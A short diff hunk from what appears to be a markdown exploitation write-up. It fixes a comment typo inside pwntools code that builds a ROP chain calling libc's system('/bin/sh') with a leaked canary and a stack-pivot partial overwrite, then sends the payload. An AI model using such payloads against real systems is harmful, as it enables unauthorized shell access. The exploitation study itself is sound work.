@@ -1329,7 +1329,7 @@ payload=p64(pop_rdi) + p64(next(libc.search(b'/bin/sh')))
 payload+=p64(libc.sym['system'])	#ROPchain
 payload+=p64(canary)
 payload+=p64(stack_leak)	#stack pivot
-payload+=b'\xa0'		#leave ,ret 
+payload+=b'\xa0'		#leave, ret 
 p.sendafter(b'>',payload)
 ```
 
